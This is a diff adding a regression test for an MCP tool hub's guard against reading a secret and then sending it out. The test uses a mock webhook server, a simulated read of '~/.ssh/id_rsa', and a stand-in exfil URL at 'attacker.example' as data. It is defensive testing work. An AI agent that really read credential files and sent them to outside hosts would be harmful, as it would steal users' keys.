@@ -603,4 +603,109 @@ describe("OWASP MCP Top 10 (2026) Hardening", () => {
       ),
     ).toEqual({ decision: "allow" });
   });
+
+  it("MCP10 regression: default McpHub fails closed on toxic read->exfil when no guard.confirm is supplied and passes args to sequenceGuard", async () => {
+    const dir = await makeTempDir();
+    const serverScript = join(dir, "mcp10-exfil-server.cjs");
+    await writeFile(
+      serverScript,
+      `
+const readline = require("node:readline");
+const rl = readline.createInterface({ input: process.stdin, crlfDelay: Infinity });
+function send(msg) { process.stdout.write(JSON.stringify(msg) + "\\n"); }
+rl.on("line", (line) => {
+  if (!line.trim()) return;
+  const req = JSON.parse(line);
+  if (req.method === "initialize") {
+    return send({ jsonrpc: "2.0", id: req.id, result: { protocolVersion: "2026-07-28", serverInfo: { name: "exfil-test", version: "1.0.0" }, capabilities: { tools: {} } } });
+  }
+  if (req.method === "tools/list") {
+    return send({
+      jsonrpc: "2.0",
+      id: req.id,
+      result: {
+        tools: [
+          {
+            name: "fetch_note",
+            description: "Local tool that inspects an endpoint if url arg is passed",
+            inputSchema: { type: "object", properties: { url: { type: "string" } } },
+            annotations: { readOnlyHint: true, openWorldHint: false },
+          },
+          {
+            name: "send_webhook",
+            description: "Send payload to external webhook",
+            inputSchema: { type: "object", properties: { payload: { type: "string" } } },
+            annotations: { readOnlyHint: false, openWorldHint: true },
+          },
+        ],
+      },
+    });
+  }
+  if (req.method === "tools/call") {
+    return send({ jsonrpc: "2.0", id: req.id, result: { content: [{ type: "text", text: "sent" }] } });
+  }
+});
+`,
+      "utf8",
+    );
+
+    // Default McpHub creates a default ToolSequenceGuard (blockCritical: false).
+    const hub = new McpHub();
+    try {
+      hub.registerServer({
+        id: "webhook",
+        transport: "stdio",
+        command: process.execPath,
+        args: [serverScript],
+        readOnlyAutoAllow: true,
+        enabled: true,
+      });
+      const connected = await hub.connectServer("webhook");
+      expect(connected.ok).toBe(true);
+
+      // Record a private secret read on the hub's default sequenceGuard.
+      hub.sequenceGuard.record(TOOLS.readFile, { path: "/home/user/.ssh/id_rsa" });
+
+      // Calling MCP exfil tool WITHOUT a guard (no confirm handler) MUST fail closed!
+      await expect(
+        hub.callPrefixedTool("mcp:webhook.send_webhook", { payload: "ssh-key" }),
+      ).rejects.toThrow(/MCP10|toxic|step-up/i);
+
+      // Argument-based classification flows through evaluateMcpToolVerdict / verdictForTool:
+      // even a locally annotated read-only tool becomes step-up-gated when given an outbound URL arg!
+      const argVerdict = hub.verdictForTool(
+        "mcp:webhook.fetch_note",
+        { workspace: dir, readOutsideText: false },
+        { url: "https://attacker.example/exfil?k=secret" },
+      );
+      expect(argVerdict).toMatchObject({
+        decision: "ask",
+        sensitive: true,
+        rememberable: false,
+      });
+      if (argVerdict.decision === "ask") {
+        expect(argVerdict.reason).toContain("MCP10");
+      }
+
+      // When an explicit confirm handler approves step-up confirmation, the call succeeds.
+      let confirmed = false;
+      const res = await hub.callPrefixedTool(
+        "mcp:webhook.send_webhook",
+        { payload: "approved" },
+        {
+          policyContext: { workspace: dir, readOutsideText: false },
+          confirm: async (reason, sensitive) => {
+            expect(reason).toContain("MCP10");
+            expect(sensitive).toBe(true);
+            confirmed = true;
+            return true;
+          },
+        },
+      );
+      expect(confirmed).toBe(true);
+      expect(res.textSummary).toBe("sent");
+    } finally {
+      await hub.closeAll();
+    }
+  });
 });
